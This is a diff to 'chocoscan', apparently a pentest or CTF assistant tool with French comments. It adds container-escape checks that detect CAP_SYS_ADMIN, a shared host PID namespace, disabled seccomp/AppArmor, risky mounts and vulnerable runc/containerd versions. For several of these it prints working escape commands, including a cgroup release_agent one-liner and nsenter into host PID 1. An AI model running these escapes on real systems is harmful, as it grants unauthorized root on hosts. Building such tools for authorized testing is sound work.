@@ -18,7 +18,7 @@ import shlex
 from urllib.parse import parse_qsl, urlsplit
 
 from chocoscan import adpaths, logins, versions, wordlists
-from chocoscan.postexploit import GTFOBINS_REF, section
+from chocoscan.postexploit import GTFOBINS_REF, scan_host_software, section
 from chocoscan.postexploit import _gtfo_key as gtfo_key
 from chocoscan.workspace import State
 
@@ -312,6 +312,57 @@ _HOST_DISK = re.compile(r"^(?:sd[a-z]|vd[a-z]|nvme\d|xvd[a-z])\w*$")
 _CAP_SYS_ADMIN = 1 << 21
 _ESCAPE_REF = ("https://book.hacktricks.xyz/linux-hardening/privilege-escalation/"
                "docker-security/docker-breakout-privilege-escalation")
+# Signaux ajoutés à la sonde (voir postexploit._container_escape_probe) : PID 1 (namespace PID
+# partagé avec l'hôte), confinement seccomp/AppArmor, user namespaces non privilégiés, montages
+# suspects hors des chemins habituels d'un conteneur.
+_PID1_RE = re.compile(r"(?m)^PID1=(\S+)$")
+_HOST_INIT = frozenset({"systemd", "init", "systemd-logind"})
+_SECCOMP_RE = re.compile(r"(?m)^SECCOMP=Seccomp:\s*(\d)$")
+_APPARMOR_RE = re.compile(r"(?m)^APPARMOR=(\S+)")
+_USERNS_RE = re.compile(r"(?m)^USERNS=(\d+)$")
+_MOUNT_RE = re.compile(r"(?m)^MOUNT=(/\S+)$")
+_NSENTER_REF = "https://book.hacktricks.xyz/linux-hardening/privilege-escalation/docker-security/namespaces/pid-namespace"
+# Versions corrigeant les évasions connues du runtime conteneur (comparaison numérique simple,
+# un éventuel suffixe -rcN étant traité à part pour runc).
+_RUNC_VER_RE = re.compile(r"(\d+)\.(\d+)\.(\d+)(?:-rc(\d+))?")
+_CONTAINERD_VER_RE = re.compile(r"(\d+)\.(\d+)\.(\d+)")
+# scan_host_software() ne garde que "\d+(\.\d+)+" (sans le suffixe -rcN) : trop imprécis pour
+# distinguer CVE-2019-5736 (corrigée en 1.0.0-rc7) de CVE-2024-21626, d'où une lecture dédiée ici.
+_RUNC_VERSION_LINE_RE = re.compile(r"(?i)\brunc version (\d+\.\d+\.\d+(?:-rc\d+)?)")
+
+
+def _runc_cve(version: str) -> tuple[str, str, str] | None:
+    """(cve, sévérité, pourquoi) si cette version de runc est vulnérable à une évasion connue."""
+    m = _RUNC_VER_RE.search(version or "")
+    if not m:
+        return None
+    major, minor, patch = int(m.group(1)), int(m.group(2)), int(m.group(3))
+    rc = int(m.group(4)) if m.group(4) else None
+    if (major, minor, patch) < (1, 0, 0) or ((major, minor, patch) == (1, 0, 0) and rc is not None and rc < 7):
+        return ("CVE-2019-5736", "high",
+                "Avant runc 1.0.0-rc7 : exécuter une commande dans ce conteneur (ou `docker exec`, "
+                "si tu peux le déclencher) en écrasant /proc/self/exe permet de réécrire le binaire "
+                "runc sur l'hôte et d'exécuter du code en root dès le prochain appel.")
+    if (major, minor, patch) < (1, 1, 12):
+        return ("CVE-2024-21626", "high",
+                "Avant runc 1.1.12 : un working directory (WORKDIR/--workdir) contrôlé par l'image ou "
+                "lu depuis /proc/self/fd fuit un descripteur de fichier de l'hôte, exploitable pour "
+                "sortir du conteneur au prochain démarrage/exec.")
+    return None
+
+
+def _containerd_cve(version: str) -> tuple[str, str, str] | None:
+    """(cve, sévérité, pourquoi) si cette version de containerd est vulnérable à CVE-2020-15257."""
+    m = _CONTAINERD_VER_RE.search(version or "")
+    if not m:
+        return None
+    major, minor, patch = int(m.group(1)), int(m.group(2)), int(m.group(3))
+    if (major, minor, patch) < (1, 3, 9) or ((major, minor) == (1, 4) and patch < 3):
+        return ("CVE-2020-15257", "medium",
+                "containerd-shim écoute sur un socket Unix abstrait sans isolation : si ce conteneur "
+                "partage le namespace réseau de l'hôte (--net=host) ou celui d'un pod avec un conteneur "
+                "privilégié, ce socket permet d'exécuter des commandes en root sur l'hôte.")
+    return None
 _INTERNAL = re.compile(r"(?m)(?:^|\s)(?:127\.0\.0\.1|::1|localhost):(\d{2,5})\b")
 _CRON_ROOT = re.compile(r"^(?:@\w+|(?:[\d*/,\-]+\s+){5})\s*root\s+(.+)$")
 _CRON_INTERPRETERS = {"sh", "bash", "dash", "python", "python3", "python2", "perl", "php", "ruby", "node"}
@@ -380,6 +431,83 @@ def _container_quests(raw: str, findings: list[dict]) -> list[dict]:
                    "fdisk -l; mount /dev/sda1 /mnt && chroot /mnt sh   # adapte /dev/sdaN (voir fdisk -l)")
         q["ref"] = _ESCAPE_REF
         out.append(q)
+    # CAP_SYS_ADMIN seule suffit, même sans --privileged et sans disque hôte visible : monter sa
+    # propre hiérarchie cgroup v1 et détourner release_agent pour faire exécuter une commande par l'hôte.
+    if caps & _CAP_SYS_ADMIN:
+        q = _quest("side:container-cgroup", "pivot", "high",
+                   "CAP_SYS_ADMIN : évasion par cgroup release_agent",
+                   "Capacité quasi-root sans avoir besoin d'un disque hôte visible ni du socket Docker : "
+                   "monte ta propre hiérarchie cgroup v1 et fais pointer son release_agent vers un script "
+                   "que l'hôte exécutera pour toi en root.",
+                   "mkdir -p /tmp/cgrp && mount -t cgroup -o memory cgroup /tmp/cgrp && mkdir -p /tmp/cgrp/x "
+                   "&& echo 1 > /tmp/cgrp/x/notify_on_release && host_path=$(sed -n "
+                   "'s/.*\\perdir=\\([^,]*\\).*/\\1/p' /etc/mtab) && echo \"$host_path/cmd\" > /tmp/cgrp/release_agent "
+                   "&& printf '#!/bin/sh\\nps aux > %s/output\\n' \"$host_path\" > /cmd && chmod a+x /cmd "
+                   "&& sh -c \"echo \\$\\$ > /tmp/cgrp/x/cgroup.procs\" && sleep 1 && cat /output   "
+                   "# cgroup v1 requis ; adapte le contrôleur si « memory » est déjà pris")
+        q["ref"] = _ESCAPE_REF
+        out.append(q)
+    # Version vulnérable de runc/containerd lue dans la sonde (CVE d'évasion connues).
+    runc_versions = {"runc": v for v in _RUNC_VERSION_LINE_RE.findall(raw)}
+    software = [{"name": "runc", "version": v} for v in runc_versions.values()]
+    software += [sw for sw in scan_host_software(raw) if sw["name"] == "containerd"]
+    for sw in software:
+        cve = (_runc_cve(sw["version"]) if sw["name"] == "runc"
+               else _containerd_cve(sw["version"]) if sw["name"] == "containerd" else None)
+        if cve:
+            cve_id, sev, why = cve
+            q = _quest(f"side:container-cve-{sw['name']}", "pivot", sev,
+                       f"{sw['name']} {sw['version']} vulnérable ({cve_id})", why,
+                       f"{sw['name']} --version   # confirme la version avant d'aller plus loin")
+            q["ref"] = f"https://nvd.nist.gov/vuln/detail/{cve_id}"
+            out.append(q)
+    # PID 1 vu depuis le conteneur = celui de l'hôte (systemd/init) : namespace PID partagé (--pid=host).
+    pid1 = next(iter(_PID1_RE.findall("\n".join(lines))), "")
+    if pid1 in _HOST_INIT:
+        q = _quest("side:container-hostpid", "pivot", "high",
+                   "Namespace PID partagé avec l'hôte (--pid=host)",
+                   f"Le PID 1 vu depuis ce conteneur est « {pid1} », celui de l'hôte : les processus de "
+                   "l'hôte sont visibles ici. Avec un accès root dans le conteneur, rejoins les namespaces "
+                   "de l'hôte via son PID 1 pour en devenir root (faux positif rare : une image qui lance "
+                   "volontairement systemd).",
+                   "nsenter --target 1 --mount --uts --ipc --net --pid -- /bin/sh")
+        q["ref"] = _NSENTER_REF
+        out.append(q)
+    # Confinement désactivé : seccomp non filtré ou profil AppArmor « unconfined ».
+    seccomp = next(iter(_SECCOMP_RE.findall("\n".join(lines))), "")
+    apparmor = next(iter(_APPARMOR_RE.findall("\n".join(lines))), "")
+    if seccomp == "0" or apparmor == "unconfined":
+        parts = []
+        if seccomp == "0":
+            parts.append("seccomp désactivé (aucun filtre de syscalls)")
+        if apparmor == "unconfined":
+            parts.append("AppArmor « unconfined »")
+        out.append(_quest("side:container-confinement", "pivot", "medium",
+                          "Confinement désactivé (" + ", ".join(parts) + ")",
+                          "Lancé avec --security-opt seccomp=unconfined/apparmor=unconfined ou --privileged : "
+                          "des syscalls normalement bloqués (mount, ptrace, unshare…) sont disponibles, ce qui "
+                          "facilite les techniques d'évasion ci-dessus et l'exploitation d'un éventuel CVE noyau.",
+                          "grep Seccomp /proc/self/status; cat /proc/self/attr/current 2>/dev/null"))
+    # User namespaces non privilégiés activés : surface d'attaque noyau en plus (CVE-2022-0185, overlayfs…).
+    userns = next(iter(_USERNS_RE.findall("\n".join(lines))), "")
+    if userns.isdigit() and int(userns) > 0:
+        out.append(_quest("side:container-userns", "pivot", "low",
+                          "User namespaces non privilégiés activés",
+                          f"max_user_namespaces = {userns} : tu peux créer un user namespace sans droits "
+                          "particuliers (unshare -rU), ce qui a servi de point d'entrée à plusieurs CVE "
+                          "noyau (CVE-2022-0185, overlayfs CVE-2023-0386…). Compare `uname -r` aux CVE "
+                          "connues dans l'onglet Recherche d'exploits et CVE.",
+                          "uname -r; unshare -rU id"))
+    # Montages suspects hors des chemins habituels d'un conteneur : peut-être un bout de l'hôte collé par erreur.
+    mounts = [m for m in dict.fromkeys(_MOUNT_RE.findall("\n".join(lines))) if m not in ("/.dockerenv",)]
+    if mounts:
+        out.append(_quest("side:container-mounts", "pivot", "medium",
+                          "Montage(s) hors des chemins habituels du conteneur",
+                          "Visible(s) dans /proc/1/mountinfo, en dehors de /proc, /sys, /dev, /run, /tmp, "
+                          "/etc : à inspecter, ça peut être un bout du disque de l'hôte collé par erreur "
+                          "(configuration, secrets, voire un chemin inscriptible relu par l'hôte) : " +
+                          ", ".join(mounts[:5]),
+                          "ls -la " + " ".join(shlex.quote(m) for m in mounts[:5])))
     # Orientation : la vraie cible est l'hôte, et quoi faire si rien d'évident ne sort.
     out.append(_quest("side:container", "pivot", "medium", "Tu es dans un conteneur",
                       "La vraie cible est l'hôte. Pas de sortie évidente ? Regarde les variables "
